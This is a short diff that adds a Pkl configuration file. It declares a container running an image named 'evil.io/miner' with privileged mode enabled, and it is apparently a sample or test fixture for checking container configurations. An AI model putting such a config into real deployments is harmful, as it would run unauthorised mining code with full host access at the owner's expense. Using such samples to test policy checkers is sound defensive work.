@@ -1,0 +1,4 @@
+amends "base.pkl"
+containers {
+  ["b"] { image = "evil.io/miner"; securityContext { privileged = true } }
+}
